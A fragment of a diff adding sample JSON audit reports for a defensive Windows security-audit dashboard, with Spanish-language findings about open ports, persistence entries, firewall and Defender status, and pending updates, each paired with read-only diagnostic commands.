+              "action": "Comprueba el proceso con `tasklist /FI \"PID eq 7012\"`."
+            },
+            {
+              "sev": "media",
+              "category": "persistencia",
+              "title": "Tarea programada activa fuera de línea base: \\UserTools\\BackupDocs",
+              "msg": "Acción: C:\\Users\\auditor\\Tools\\backup-docs.exe --daily",
+              "explain": "Las tareas programadas fuera de \\Microsoft\\ permiten ejecuciones periódicas automáticas.",
+              "action": "Comprueba su origen con `schtasks /Query /TN \"\\UserTools\\BackupDocs\" /FO LIST /V`."
+            },
+            {
+              "sev": "baja",
+              "category": "paquetes",
+              "title": "2 actualización(es) disponibles en winget",
+              "msg": "winget informa 2 paquete(s) con versión más reciente.",
+              "explain": "Mantener las aplicaciones al día corrige fallos de seguridad conocidos en software de escritorio.",
+              "action": "Consulta los detalles en la pestaña Resumen o con `winget upgrade`."
+            }
+          ],
+          "listening": [
+            {"proto": "udp", "addr": "0.0.0.0", "port": 5353, "pid": 2104, "proc": "msedge.exe", "scope": "red", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.1", "port": 5432, "pid": 4820, "proc": "postgres.exe", "scope": "local", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.1", "port": 9222, "pid": 7012, "proc": "code.exe", "scope": "local", "expected": false}
+          ],
+          "established": [
+            {"proto": "tcp", "local": "192.168.1.52:52410", "peer": "203.0.113.10:443", "peer_ip": "203.0.113.10", "peer_port": "443", "pid": 4120, "proc": "msedge.exe", "known": true}
+          ],
+          "net_ok": true,
+          "procs": [
+            {"user": "Console", "pid": 4120, "cpu": 31.2, "mem": 5.8, "mem_mb": 950.2, "cmd": "msedge.exe"},
+            {"user": "Console", "pid": 7012, "cpu": 21.5, "mem": 4.9, "mem_mb": 802.8, "cmd": "code.exe"},
+            {"user": "Console", "pid": 2980, "cpu": 4.4, "mem": 3.0, "mem_mb": 491.5, "cmd": "explorer.exe"}
+          ],
+          "failed": [],
+          "running_count": 95,
+          "remote_access": {
+            "rdp_listening": false,
+            "ssh_listening": false,
+            "smb_exposed": false,
+            "ports": [
+              {"port": 3389, "name": "RDP", "listening": false, "exposed_network": false, "scope": null, "addr": "", "proc": ""},
+              {"port": 22, "name": "OpenSSH", "listening": false, "exposed_network": false, "scope": null, "addr": "", "proc": ""},
+              {"port": 445, "name": "SMB", "listening": false, "exposed_network": false, "scope": null, "addr": "", "proc": ""}
+            ]
+          },
+          "ssh": {"listening22": false, "rdp_listening3389": false, "smb_exposed445": false, "accepted": null, "failed": null, "authorized_keys_bytes": null, "authorized_keys_count": 0, "window_days": 7},
+          "firewall": {
+            "engine": "windows_defender_firewall",
+            "checked": true,
+            "status": "active",
+            "profiles": [
+              {"key": "domain", "name": "Dominio", "state": "on", "inbound": "deny", "outbound": "allow", "policy_raw": "BlockInbound,AllowOutbound"},
+              {"key": "private", "name": "Privado", "state": "on", "inbound": "deny", "outbound": "allow", "policy_raw": "BlockInbound,AllowOutbound"},
+              {"key": "public", "name": "Público", "state": "on", "inbound": "deny", "outbound": "allow", "policy_raw": "BlockInbound,AllowOutbound"}
+            ],
+            "defaults": {"incoming": "deny", "outgoing": "allow", "routed": null, "raw": "BlockInbound,AllowOutbound"},
+            "rules_total": 1,
+            "rules": [{"to": "5353/UDP", "action": "ALLOW IN", "from": "LocalSubnet", "comment": "mDNS (UDP-In)", "profile": "Private"}],
+            "raw": "Domain Profile Settings: ON\nPrivate Profile Settings: ON\nPublic Profile Settings: ON"
+          },
+          "defender": {
+            "checked": true,
+            "available": true,
+            "antivirus_enabled": true,
+            "realtime_enabled": true,
+            "service_enabled": true,
+            "antispyware_enabled": true,
+            "signature_age_days": 0,
+            "quick_scan_age_days": 1,
+            "raw": "{\"AntivirusEnabled\":true,\"RealTimeProtectionEnabled\":true,\"AMServiceEnabled\":true,\"AntispywareEnabled\":true,\"AntivirusSignatureAge\":0,\"QuickScanAge\":1}"
+          },
+          "updates": {
+            "manager": "winget",
+            "checked": true,
+            "upgradable": 2,
+            "list": [
+              {"name": "Python 3.12", "repo": "winget", "id": "Python.Python.3.12", "current_version": "3.12.8", "new_version": "3.12.9", "arch": "Python.Python.3.12", "raw": "Python 3.12  Python.Python.3.12  3.12.8  3.12.9  winget"},
+              {"name": "7-Zip", "repo": "winget", "id": "7zip.7zip", "current_version": "24.08", "new_version": "24.09", "arch": "7zip.7zip", "raw": "7-Zip  7zip.7zip  24.08  24.09  winget"}
+            ],
+            "total_truncated": false
+          },
+          "files": {
+            "run_entries": [
+              {"hive": "HKLM", "key": "Run", "name": "SecurityHealth", "command": "%windir%\\system32\\SecurityHealthSystray.exe", "suspicious": false, "known": true}
+            ],
+            "autostart": [],
+            "autostart_extra": [],
+            "scheduled_tasks": [
+              {"name": "\\UserTools\\BackupDocs", "status": "Ready", "command": "C:\\Users\\auditor\\Tools\\backup-docs.exe --daily", "author": "auditor", "run_as": "auditor", "suspicious": false, "known": false},
+              {"name": "\\VendorTools\\CleanLogs", "status": "Ready", "command": "C:\\Program Files\\VendorTools\\clean.exe --quiet", "author": "auditor", "run_as": "auditor", "suspicious": false, "known": true}
+            ],
+            "scheduled_tasks_total": 2
+          },
+          "skipped": [],
+          "errors": []
+        }
+      },
+      {
+        "file": "audit-win-2026-03-14_193000.json",
+        "data": {
+          "schema_version": 3,
+          "os": "windows",
+          "os_detail": "Windows 11 (10.0.26100)",
+          "ts": "2026-03-14T19:30:00",
+          "host": "workstation-win-demo",
+          "user": "auditor",
+          "is_root": false,
+          "is_admin": false,
+          "status": "SIN NOVEDADES",
+          "score": 100,
+          "baseline": {"path": "C:\\Users\\auditor\\AppData\\Local\\linux-audit-panel\\baseline.json", "loaded": true, "source": "file"},
+          "findings": [],
+          "listening": [
+            {"proto": "udp", "addr": "0.0.0.0", "port": 5353, "pid": 2104, "proc": "msedge.exe", "scope": "red", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.1", "port": 5432, "pid": 4820, "proc": "postgres.exe", "scope": "local", "expected": true}
+          ],
+          "established": [
+            {"proto": "tcp", "local": "192.168.1.52:52904", "peer": "203.0.113.10:443", "peer_ip": "203.0.113.10", "peer_port": "443", "pid": 4120, "proc": "msedge.exe", "known": true}
+          ],
+          "net_ok": true,
+          "procs": [
+            {"user": "Console", "pid": 4120, "cpu": 24.8, "mem": 5.3, "mem_mb": 868.4, "cmd": "msedge.exe"},
+            {"user": "Console", "pid": 2980, "cpu": 4.1, "mem": 2.9, "mem_mb": 475.2, "cmd": "explorer.exe"},
+            {"user": "Services", "pid": 4820, "cpu": 1.2, "mem": 1.1, "mem_mb": 180.2, "cmd": "postgres.exe"}
+          ],
+          "failed": [],
+          "running_count": 94,
+          "remote_access": {
+            "rdp_listening": false,
+            "ssh_listening": false,
+            "smb_exposed": false,
+            "ports": [
+              {"port": 3389, "name": "RDP", "listening": false, "exposed_network": false, "scope": null, "addr": "", "proc": ""},
+              {"port": 22, "name": "OpenSSH", "listening": false, "exposed_network": false, "scope": null, "addr": "", "proc": ""},
+              {"port": 445, "name": "SMB", "listening": false, "exposed_network": false, "scope": null, "addr": "", "proc": ""}
+            ]
+          },
+          "ssh": {"listening22": false, "rdp_listening3389": false, "smb_exposed445": false, "accepted": null, "failed": null, "authorized_keys_bytes": null, "authorized_keys_count": 0, "window_days": 7},
+          "firewall": {
+            "engine": "windows_defender_firewall",
+            "checked": true,
+            "status": "active",
+            "profiles": [
+              {"key": "domain", "name": "Dominio", "state": "on", "inbound": "deny", "outbound": "allow", "policy_raw": "BlockInbound,AllowOutbound"},
+              {"key": "private", "name": "Privado", "state": "on", "inbound": "deny", "outbound": "allow", "policy_raw": "BlockInbound,AllowOutbound"},
+              {"key": "public", "name": "Público", "state": "on", "inbound": "deny", "outbound": "allow", "policy_raw": "BlockInbound,AllowOutbound"}
+            ],
+            "defaults": {"incoming": "deny", "outgoing": "allow", "routed": null, "raw": "BlockInbound,AllowOutbound"},
+            "rules_total": 1,
+            "rules": [{"to": "5353/UDP", "action": "ALLOW IN", "from": "LocalSubnet", "comment": "mDNS (UDP-In)", "profile": "Private"}],
+            "raw": "Domain Profile Settings: ON\nPrivate Profile Settings: ON\nPublic Profile Settings: ON"
+          },
+          "defender": {
+            "checked": true,
+            "available": true,
+            "antivirus_enabled": true,
+            "realtime_enabled": true,
+            "service_enabled": true,
+            "antispyware_enabled": true,
+            "signature_age_days": 0,
+            "quick_scan_age_days": 0,
+            "raw": "{\"AntivirusEnabled\":true,\"RealTimeProtectionEnabled\":true,\"AMServiceEnabled\":true,\"AntispywareEnabled\":true,\"AntivirusSignatureAge\":0,\"QuickScanAge\":0}"
+          },
+          "updates": {"manager": "winget", "checked": true, "upgradable": 0, "list": [], "total_truncated": false},
+          "files": {
+            "run_entries": [
+              {"hive": "HKLM", "key": "Run", "name": "SecurityHealth", "command": "%windir%\\system32\\SecurityHealthSystray.exe", "suspicious": false, "known": true}
+            ],
+            "autostart": [],
+            "autostart_extra": [],
+            "scheduled_tasks": [
+              {"name": "\\UserTools\\BackupDocs", "status": "Ready", "command": "C:\\Users\\auditor\\Tools\\backup-docs.exe --daily", "author": "auditor", "run_as": "auditor", "suspicious": false, "known": true},
+              {"name": "\\VendorTools\\CleanLogs", "status": "Ready", "command": "C:\\Program Files\\VendorTools\\clean.exe --quiet", "author": "auditor", "run_as": "auditor", "suspicious": false, "known": true}
+            ],
+            "scheduled_tasks_total": 2
+          },
+          "skipped": [],
+          "errors": []
+        }
+      },
+      {
+        "file": "audit-win-2026-03-15_185000.json",
+        "data": {
+          "schema_version": 3,
+          "os": "windows",
+          "os_detail": "Windows 11 (10.0.26100)",
+          "ts": "2026-03-15T18:50:00",
+          "host": "workstation-win-demo",
+          "user": "auditor",
+          "is_root": false,
+          "is_admin": false,
+          "status": "URGENTE",
+          "score": 39,
+          "baseline": {"path": "C:\\Users\\auditor\\AppData\\Local\\linux-audit-panel\\baseline.json", "loaded": true, "source": "file"},
+          "findings": [
+            {
+              "sev": "alta",
+              "category": "ssh",
+              "title": "Puerto de acceso remoto SMB (445) expuesto a la red",
+              "msg": "tcp/445 (System) escuchando en 0.0.0.0.",
+              "explain": "Exponer SMB (puerto 445) hacia la red aumenta el riesgo de intrusión lateral o ataques de fuerza bruta si no lo necesitas activo.",
+              "action": "Verifica el servicio con `netstat -ano | findstr :445` y revisa las reglas entrantes en Windows Defender Firewall."
+            },
+            {
+              "sev": "media",
+              "category": "red",
+              "title": "Conexión saliente a IP no habitual (node.exe)",
+              "msg": "tcp 192.168.1.52:54910 -> 198.51.100.24:443 (node.exe)",
+              "explain": "Una conexión establecida hacia una dirección fuera de tus prefijos conocidos o navegadores habituales conviene comprobarla.",
+              "action": "Revisa la conexión con `netstat -ano | findstr 198.51.100.24` y verifica el ejecutable en el Administrador de tareas."
+            },
+            {
+              "sev": "media",
+              "category": "persistencia",
+              "title": "Entrada nueva en Registro (HKCU\\Run): DevTrayApp",
+              "msg": "DevTrayApp = \"C:\\Users\\auditor\\AppData\\Local\\DevTray\\devtray.exe\" --minimized",
+              "explain": "Los programas listados en claves Run/RunOnce se inician automáticamente al arrancar Windows o iniciar sesión.",
+              "action": "Confirma si corresponde a una aplicación que instalaste; si es legítima, añádela a `windows_run_entries` en tu línea base."
+            },
+            {
+              "sev": "media",
+              "category": "persistencia",
+              "title": "Archivos nuevos en la carpeta Inicio de usuario (Startup)",
+              "msg": "Elementos fuera de línea base: QuickNotes.lnk",
+              "explain": "Cualquier acceso directo o script en la carpeta Startup se ejecuta automáticamente al iniciar tu sesión.",
+              "action": "Inspecciona el destino de cada archivo en `%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup`."
+            },
+            {
+              "sev": "baja",
+              "category": "paquetes",
+              "title": "4 actualización(es) disponibles en winget",
+              "msg": "winget informa 4 paquete(s) con versión más reciente.",
+              "explain": "Mantener las aplicaciones al día corrige fallos de seguridad conocidos en software de escritorio.",
+              "action": "Consulta los detalles en la pestaña Resumen o con `winget upgrade`."
+            },
+            {
+              "sev": "info",
+              "category": "red",
+              "title": "Puerto local fuera de línea base: tcp/5173",
+              "msg": "tcp/5173 (PID 8810) escuchando en 127.0.0.1.",
+              "explain": "Aunque solo escucha en loopback (127.0.0.1/::1), conviene confirmar qué aplicación local abrió este puerto.",
+              "action": "Comprueba el proceso con `tasklist /FI \"PID eq 8810\"`."
+            }
+          ],
+          "listening": [
+            {"proto": "tcp", "addr": "0.0.0.0", "port": 445, "pid": 4, "proc": "System", "scope": "red", "expected": false},
+            {"proto": "udp", "addr": "0.0.0.0", "port": 5353, "pid": 2104, "proc": "msedge.exe", "scope": "red", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.1", "port": 5173, "pid": 8810, "proc": "", "scope": "local", "expected": false},
+            {"proto": "tcp", "addr": "127.0.0.1", "port": 5432, "pid": 4820, "proc": "postgres.exe", "scope": "local", "expected": true}
+          ],
+          "established": [
+            {"proto": "tcp", "local": "192.168.1.52:54910", "peer": "198.51.100.24:443", "peer_ip": "198.51.100.24", "peer_port": "443", "pid": 9412, "proc": "node.exe", "known": false},
+            {"proto": "tcp", "local": "192.168.1.52:54408", "peer": "203.0.113.10:443", "peer_ip": "203.0.113.10", "peer_port": "443", "pid": 4120, "proc": "msedge.exe", "known": true},
+            {"proto": "tcp", "local": "192.168.1.52:54415", "peer": "192.0.2.88:443", "peer_ip": "192.0.2.88", "peer_port": "443", "pid": 4120, "proc": "msedge.exe", "known": true},
+            {"proto": "tcp", "local": "127.0.0.1:49820", "peer": "127.0.0.1:5432", "peer_ip": "127.0.0.1", "peer_port": "5432", "pid": 9610, "proc": "python.exe", "known": true}
+          ],
+          "net_ok": true,
+          "procs": [
+            {"user": "Console", "pid": 4120, "cpu": 46.2, "mem": 6.9, "mem_mb": 1130.5, "cmd": "msedge.exe"},
+            {"user": "Console", "pid": 9120, "cpu": 28.4, "mem": 5.2, "mem_mb": 852.0, "cmd": "code.exe"},
+            {"user": "Console", "pid": 9412, "cpu": 16.5, "mem": 2.6, "mem_mb": 426.0, "cmd": "node.exe"},
+            {"user": "Console", "pid": 9610, "cpu": 8.9, "mem": 1.3, "mem_mb": 213.0, "cmd": "python.exe"},
+            {"user": "Console", "pid": 2980, "cpu": 5.1, "mem": 3.0, "mem_mb": 491.5, "cmd": "explorer.exe"},
+            {"user": "Services", "pid": 4820, "cpu": 2.4, "mem": 1.2, "mem_mb": 196.6, "cmd": "postgres.exe"}
+          ],
+          "failed": [],
+          "running_count": 96,
+          "remote_access": {
+            "rdp_listening": false,
+            "ssh_listening": false,
+            "smb_exposed": true,
+            "ports": [
+              {"port": 3389, "name": "RDP", "listening": false, "exposed_network": false, "scope": null, "addr": "", "proc": ""},
+              {"port": 22, "name": "OpenSSH", "listening": false, "exposed_network": false, "scope": null, "addr": "", "proc": ""},
+              {"port": 445, "name": "SMB", "listening": true, "exposed_network": true, "scope": "red", "addr": "0.0.0.0", "proc": "System"}
+            ]
+          },
+          "ssh": {"listening22": false, "rdp_listening3389": false, "smb_exposed445": true, "accepted": null, "failed": null, "authorized_keys_bytes": null, "authorized_keys_count": 0, "window_days": 7},
+          "firewall": {
+            "engine": "windows_defender_firewall",
+            "checked": true,
+            "status": "active",
+            "profiles": [
+              {"key": "domain", "name": "Dominio", "state": "on", "inbound": "deny", "outbound": "allow", "policy_raw": "BlockInbound,AllowOutbound"},
+              {"key": "private", "name": "Privado", "state": "on", "inbound": "deny", "outbound": "allow", "policy_raw": "BlockInbound,AllowOutbound"},
+              {"key": "public", "name": "Público", "state": "on", "inbound": "deny", "outbound": "allow", "policy_raw": "BlockInbound,AllowOutbound"}
+            ],
+            "defaults": {"incoming": "deny", "outgoing": "allow", "routed": null, "raw": "BlockInbound,AllowOutbound"},
+            "rules_total": 2,
+            "rules": [
+              {"to": "445/TCP", "action": "ALLOW IN", "from": "LocalSubnet", "comment": "Compartir archivos e impresoras (SMB-In)", "profile": "Private"},
+              {"to": "5353/UDP", "action": "ALLOW IN", "from": "LocalSubnet", "comment": "mDNS (UDP-In)", "profile": "Private"}
+            ],
+            "raw": "Domain Profile Settings:\nState                                 ON\nFirewall Policy                       BlockInbound,AllowOutbound\n\nPrivate Profile Settings:\nState                                 ON\nFirewall Policy                       BlockInbound,AllowOutbound\n\nPublic Profile Settings:\nState                                 ON\nFirewall Policy                       BlockInbound,AllowOutbound"
+          },
+          "defender": {
+            "checked": true,
+            "available": true,
+            "antivirus_enabled": true,
+            "realtime_enabled": true,
+            "service_enabled": true,
+            "antispyware_enabled": true,
+            "signature_age_days": 0,
+            "quick_scan_age_days": 1,
+            "raw": "{\"AntivirusEnabled\":true,\"RealTimeProtectionEnabled\":true,\"AMServiceEnabled\":true,\"AntispywareEnabled\":true,\"AntivirusSignatureAge\":0,\"QuickScanAge\":1}"
+          },
+          "updates": {
+            "manager": "winget",
+            "checked": true,
+            "upgradable": 4,
+            "list": [
+              {"name": "Visual Studio Code", "repo": "winget", "id": "Microsoft.VisualStudioCode", "current_version": "1.97.2", "new_version": "1.98.0", "arch": "Microsoft.VisualStudioCode", "raw": "Visual Studio Code  Microsoft.VisualStudioCode  1.97.2  1.98.0  winget"},
+              {"name": "Git", "repo": "winget", "id": "Git.Git", "current_version": "2.48.0", "new_version": "2.48.1", "arch": "Git.Git", "raw": "Git  Git.Git  2.48.0  2.48.1  winget"},
+              {"name": "Node.js LTS", "repo": "winget", "id": "OpenJS.NodeJS.LTS", "current_version": "22.13.1", "new_version": "22.14.0", "arch": "OpenJS.NodeJS.LTS", "raw": "Node.js LTS  OpenJS.NodeJS.LTS  22.13.1  22.14.0  winget"},
+              {"name": "7-Zip", "repo": "winget", "id": "7zip.7zip", "current_version": "24.08", "new_version": "24.09", "arch": "7zip.7zip", "raw": "7-Zip  7zip.7zip  24.08  24.09  winget"}
+            ],
+            "total_truncated": false
+          },
+          "files": {
+            "run_entries": [
+              {"hive": "HKCU", "key": "Run", "name": "DevTrayApp", "command": "\"C:\\Users\\auditor\\AppData\\Local\\DevTray\\devtray.exe\" --minimized", "suspicious": false, "known": false},
+              {"hive": "HKLM", "key": "Run", "name": "SecurityHealth", "command": "%windir%\\system32\\SecurityHealthSystray.exe", "suspicious": false, "known": true}
+            ],
+            "autostart": ["QuickNotes.lnk"],
+            "autostart_extra": ["QuickNotes.lnk"],
+            "scheduled_tasks": [
+              {"name": "\\UserTools\\BackupDocs", "status": "Ready", "command": "C:\\Users\\auditor\\Tools\\backup-docs.exe --daily", "author": "auditor", "run_as": "auditor", "suspicious": false, "known": true},
+              {"name": "\\VendorTools\\CleanLogs", "status": "Ready", "command": "C:\\Program Files\\VendorTools\\clean.exe --quiet", "author": "auditor", "run_as": "auditor", "suspicious": false, "known": true}
+            ],
+            "scheduled_tasks_total": 2
+          },
+          "skipped": [],
+          "errors": []
+        }
+      }
+    ]
+  }
+}
